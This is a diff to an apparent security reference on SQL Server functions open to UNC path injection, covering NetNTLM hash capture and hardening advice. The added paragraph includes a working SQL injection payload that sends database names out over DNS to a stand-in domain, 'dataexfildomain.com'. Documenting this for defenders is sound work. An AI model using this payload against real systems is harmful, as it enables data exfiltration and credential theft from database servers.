@@ -2,9 +2,16 @@
 
 This is a list of native SQL Server functions/commands that support UNC path [injections] by default. The primary concern is that least privilege SQL/Windows logins will have the ability to perform UNC path injection attacks against the native SQL Server functions to obtain the NetNTLM password hash for the SQL Server service account. The SQL Server service account has sysadmin privileges by default in all versions of SQL Server.  As result, UNC path injection can be used as a semi-reliable privilege escalation technique if the password hash can be cracked offline or relayed to another server. 
 
+Also, UNC path injection can be used to for out-of-band data exfiltration over DNS sub domains during SQL injection attacks.  Any of the techniques below could be leveraged to that end. For example, the injection below would perform a DNS query for "master.dataexfildomain.com".
+<pre>
+SELECT * FROM fn_trace_gettable('\\'+(SELECT name from master..sysdatabases where database_id=1)+'.dataexfildomain.com',default)
+</pre>
+
 **General Recommendations**
 
 REVOKE default permissions from the public role that allows the execution of stored procedures/functions that can be used to perform UNC path injection.  Do not provide SQL/Windows logins with execute permission on stored procedures/functions that can be used to perform UNC path injection unless it is required for a defined business purpose. Also, ensure that the [MS16-136](https://technet.microsoft.com/library/security/MS16-136) patch has been applied to prevent exploitation of UNC path injection in the BACKUP and RESTORE functions.  Please note that no patch is available for SQL Server 2008 and prior.
+
+
 
 Note: This list is most likely not complete.
 
